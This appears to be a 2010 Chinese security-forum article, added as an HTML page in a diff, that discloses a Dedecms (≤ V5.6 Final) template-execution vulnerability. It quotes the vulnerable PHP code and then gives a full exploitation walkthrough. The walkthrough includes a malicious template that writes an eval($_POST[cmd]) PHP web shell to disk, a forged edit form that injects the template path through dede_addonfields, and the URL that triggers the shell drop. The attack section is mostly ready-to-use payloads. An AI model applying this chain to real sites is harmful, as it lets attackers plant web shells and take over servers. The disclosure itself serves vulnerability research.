@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Dedecms &lt;= V5.6 Final模板执行漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Dedecms &lt;= V5.6 Final模板执行漏洞</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-08-17 23:45:36
+
+<br>
+
+浏览：3220
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Dedecms &lt;= V5.6 Final模板执行漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-08-17 23:45:36</span>
+<span class="meta_comments"><a href="articles-1357.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3220</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><strong>一、漏洞介绍：</strong><br>
+<br>
+Dedecms V5.6 Final版本中的各个文件存在一系列问题，经过精心构造的含有恶意代表的模板内容可以通过用户后台的上传附件的功能上传上去，然后通过SQL注入修改附加表的模板路径为我们上传的模板路径，模板解析类：include/inc_archives_view.php没有对模板路径及名称做任何限制，则可以成功执行恶意代码。<br>
+<br>
+<strong>二、漏洞细节：</strong><br>
+<br>
+1、member/article_edit.php文件（注入）：<div id="code0"><pre><code class="php">//漏洞在member文件夹下普遍存在，$dede_addonfields是由用户提交的，可以被伪造，伪造成功即可带入sql语句，于是我们可以给附加表的内容进行update赋值。<br>
+…<br>
+//分析处理附加表数据<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $inadd_f = '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(!empty($dede_addonfields))//自己构造$dede_addonfields<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $addonfields = explode(';',$dede_addonfields);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(is_array($addonfields))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print_r($addonfields);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach($addonfields as $v)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($v=='')<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; continue;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $vs = explode(',',$v);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!isset(${$vs[0]}))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ${$vs[0]} = '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ${$vs[0]} = GetFieldValueA(${$vs[0]},$vs[1],$aid);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $inadd_f .= ','.$vs[0]." ='".${$vs[0]}."' ";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo $inadd_f;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+…<br>
+if($addtable!='')<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $upQuery = "Update `$addtable` set typeid='$typeid',body='$body'{$inadd_f},userip='$userip' where aid='$aid' ";//执行构造的sql<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!$dsql-&gt;ExecuteNoneQuery($upQuery))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ShowMsg("更新附加表 `$addtable`&nbsp;&nbsp;时出错，请联系管理员！","javascript:;");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+…</code></pre></div>2、include/inc_archives_view.php：<div id="code1"><pre><code class="php">//这是模板处理类，如果附加表的模板路径存在，直接从附加表取值；GetTempletFile获取模板文件的方法就是取的此处的模板路径，从来带进去解析。<br>
+…<br>
+//issystem==-1 表示单表模型，单表模型不支持redirecturl这类参数，因此限定内容普通模型才进行下面查询<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($this-&gt;ChannelUnit-&gt;ChannelInfos['addtable']!='' &amp;&amp; $this-&gt;ChannelUnit-&gt;ChannelInfos['issystem']!=-1)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(is_array($this-&gt;addTableRow))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;Fields['redirecturl'] = $this-&gt;addTableRow['redirecturl'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;Fields['templet'] = $this-&gt;addTableRow['templet'];//取值<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;Fields['userip'] = $this-&gt;addTableRow['userip'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;Fields['templet'] = (empty($this-&gt;Fields['templet']) ? '' : trim($this-&gt;Fields['templet']));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;Fields['redirecturl'] = (empty($this-&gt;Fields['redirecturl']) ? '' : trim($this-&gt;Fields['redirecturl']));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;Fields['userip'] = (empty($this-&gt;Fields['userip']) ? '' : trim($this-&gt;Fields['userip']));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;Fields['templet'] = $this-&gt;Fields['redirecturl'] = '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+…<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //获得模板文件位置<br>
+&nbsp; &nbsp; &nbsp; &nbsp; function GetTempletFile()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; global $cfg_basedir,$cfg_templets_dir,$cfg_df_style;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $cid = $this-&gt;ChannelUnit-&gt;ChannelInfos['nid'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!empty($this-&gt;Fields['templet']))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $filetag = MfTemplet($this-&gt;Fields['templet']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if( !ereg('/', $filetag) ) $filetag = $GLOBALS['cfg_df_style'].'/'.$filetag;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $filetag = MfTemplet($this-&gt;TypeLink-&gt;TypeInfos["temparticle"]);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tid = $this-&gt;Fields['typeid'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $filetag = str_replace('{cid}', $cid,$filetag);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $filetag = str_replace('{tid}', $tid,$filetag);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tmpfile = $cfg_basedir.$cfg_templets_dir.'/'.$filetag;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($cid=='spec')<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if( !empty($this-&gt;Fields['templet']) )<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tmpfile = $cfg_basedir.$cfg_templets_dir.'/'.$filetag;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tmpfile = $cfg_basedir.$cfg_templets_dir."/{$cfg_df_style}/article_spec.htm";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!file_exists($tmpfile))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tmpfile = $cfg_basedir.$cfg_templets_dir."/{$cfg_df_style}/".($cid=='spec' ? 'article_spec.htm' : 'article_default.htm');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $tmpfile;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }</code></pre></div><strong>三、漏洞利用：</strong><br>
+<br>
+1.上传一个模板文件：<br>
+<br>
+注册一个用户，进入用户管理后台，发表一篇文章，上传一个图片，然后在附件管理里，把图片替换为我们精心构造的模板，比如图片名称是：<br>
+uploads/userup/2/12OMX04-15A.jpg<br>
+<br>
+模板内容是（如果限制图片格式，加gif89a）：<div id="code2"><pre><code class="php">{dede:name runphp='yes'}<br>
+$fp = @fopen("1.php", 'a');<br>
+@fwrite($fp, '&lt;'.'?php'."\r\n\r\n".'eval($_POST[cmd])'."\r\n\r\n?"."&gt;\r\n");<br>
+@fclose($fp);<br>
+{/dede:name}</code></pre></div>2.修改刚刚发表的文章，查看源文件，构造一个表单：<div id="code3"><pre><code class="vb">&lt;form class="mTB10 mL10 mR10" name="addcontent" id="addcontent" action="http://127.0.0.1/dede/member/article_edit.php" method="post" enctype="multipart/form-data" onsubmit="return checkSubmit();"&gt;<br>
+&lt;input type="hidden" name="dopost" value="save" /&gt;<br>
+&lt;input type="hidden" name="aid" value="2" /&gt;<br>
+&lt;input type="hidden" name="idhash" value="f5f682c8d76f74e810f268fbc97ddf86" /&gt;<br>
+&lt;input type="hidden" name="channelid" value="1" /&gt;<br>
+&lt;input type="hidden" name="oldlitpic" value="" /&gt;<br>
+&lt;input type="hidden" name="sortrank" value="1275972263" /&gt;<br>
+<br>
+&lt;div id="mainCp"&gt;<br>
+&lt;h3 class="meTitle"&gt;&lt;strong&gt;修改文章&lt;/strong&gt;&lt;/h3&gt;<br>
+<br>
+&lt;div class="postForm"&gt;<br>
+&lt;label&gt;标题：&lt;/label&gt;<br>
+&lt;input&nbsp;&nbsp;name="title" type="text" id="title" value="11233ewsad" maxlength="100" class="intxt"/&gt;<br>
+<br>
+&lt;label&gt;标签TAG：&lt;/label&gt;<br>
+&lt;input name="tags" type="text" id="tags"&nbsp;&nbsp;value="hahah,test" maxlength="100" class="intxt"/&gt;(用逗号分开)<br>
+<br>
+&lt;label&gt;作者：&lt;/label&gt;<br>
+&lt;input type="text" name="writer" id="writer" value="test" maxlength="100" class="intxt" style="width:219px"/&gt;<br>
+<br>
+&lt;label&gt;隶属栏目：&lt;/label&gt;<br>
+&lt;select name='typeid' size='1'&gt;<br>
+&lt;option value='1' class='option3' selected=''&gt;测试栏目&lt;/option&gt;<br>
+&lt;/select&gt;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;span style="color:#F00"&gt;*&lt;/span&gt;(不能选择带颜色的分类)<br>
+<br>
+&lt;label&gt;我的分类：&lt;/label&gt;<br>
+&lt;select name='mtypesid' size='1'&gt;<br>
+&lt;option value='0' selected&gt;请选择分类...&lt;/option&gt;<br>
+&lt;option value='1' class='option3' selected&gt;hahahha&lt;/option&gt;<br>
+&lt;/select&gt;<br>
+<br>
+&lt;label&gt;信息摘要：&lt;/label&gt;<br>
+&lt;textarea name="description" id="description"&gt;1111111&lt;/textarea&gt;<br>
+(内容的简要说明)<br>
+<br>
+&lt;label&gt;缩略图：&lt;/label&gt;<br>
+&lt;input name="litpic" type="file" id="litpic" onchange="SeePicNew('divpicview',this);"&nbsp;&nbsp;maxlength="100" class="intxt"/&gt;<br>
+<br>
+&lt;input type='text' name='templet'<br>
+value="../ uploads/userup/2/12OMX04-15A.jpg"&gt;<br>
+&lt;input type='text' name='dede_addonfields'<br>
+value="templet,htmltext;"&gt;（这里构造）<br>
+&lt;/div&gt;<br>
+<br>
+&lt;!-- 表单操作区域 --&gt;<br>
+&lt;h3 class="meTitle"&gt;详细内容&lt;/h3&gt;<br>
+<br>
+&lt;div class="contentShow postForm"&gt;<br>
+&lt;input type="hidden" id="body" name="body" value="&amp;lt;div&amp;gt;&amp;lt;a href=&amp;quot;[img]http://127.0.0.1/dede/uploads/userup/2/12OMX04-15A.jpg[/img]&amp;quot; target=&amp;quot;_blank&amp;quot;&amp;gt;&amp;lt;img border=&amp;quot;0&amp;quot; alt=&amp;quot;&amp;quot; src=&amp;quot;[img]http://127.0.0.1/dede/uploads/userup/2/12OMX04-15A.jpg[/img]&amp;quot; width=&amp;quot;1010&amp;quot; height=&amp;quot;456&amp;quot; /&amp;gt;&amp;lt;/a&amp;gt;&amp;lt;/div&amp;gt; &amp;lt;p&amp;gt;&amp;amp;lt;?phpinfo()?&amp;amp;gt;1111111&amp;lt;/p&amp;gt;" style="display:none" /&gt;&lt;input type="hidden" id="body___Config" value="FullPage=false" style="display:none" /&gt;&lt;iframe id="body___Frame" src="/dede/include/FCKeditor/editor/fckeditor.html?InstanceName=body&amp;amp;Toolbar=Member" width="100%" height="350" frameborder="0" scrolling="no"&gt;&lt;/iframe&gt;<br>
+<br>
+&lt;label&gt;验证码：&lt;/label&gt;<br>
+&lt;input name="vdcode" type="text" id="vdcode" maxlength="100" class="intxt" style='width:50px;text-transform:uppercase;' /&gt;<br>
+&lt;img src="http://127.0.0.1/dede/include/vdimgck.php" alt="看不清？点击更换" align="absmiddle" style="cursor:pointer" onclick="this.src=this.src+'?'" /&gt;<br>
+<br>
+&lt;button class="button2" type="submit"&gt;提交&lt;/button&gt;<br>
+&lt;button class="button2 ml10" type="reset" onclick="location.reload();"&gt;重置&lt;/button&gt;<br>
+&lt;/div&gt;<br>
+<br>
+&lt;/div&gt;<br>
+<br>
+&lt;/form&gt;</code></pre></div>提交，提示修改成功，则我们已经成功修改模板路径。<br>
+<br>
+3.访问修改的文章：<br>
+<br>
+假设刚刚修改的文章的aid为2，则我们只需要访问：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fdede%2Fplus%2Fview.php%3Faid%3D2" target="_blank">http://127.0.0.1/dede/plus/view.php?aid=2</a><br>
+即可以在plus目录下生成小马：1.php<br>
+<br>
+注：<br>
+漏洞很早就存在了，民间隐藏的扫地僧估计也很早就看到了，但一直只是地下潜伏或者地下使用，直到上个月初有人找我分析IIS日志的时候，我才看到，还着实分析了一会代码。因为漏洞危害比较大，所以一直没敢公布或者将细节告诉谁，只在hi群跟黑哥与flyh4t说了下，在t00ls群跟小明说了下，今天看到toby57（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhi.baidu.com%2Ftoby57%2Fblog%2Fitem%2F686b70ece294cfdc2f2e2183.html" target="_blank">http://hi.baidu.com/toby57/blog/item/686b70ece294cfdc2f2e2183.html</a>）与小明（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhi.baidu.com%2Fmr_xhming%2Fblog%2Fitem%2F5e1368b2dea0bbaad9335ab2.html" target="_blank">http://hi.baidu.com/mr_xhming/blog/item/5e1368b2dea0bbaad9335ab2.html</a>）公布了，于是我也只好把一个月前的文章发出来了~~~</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
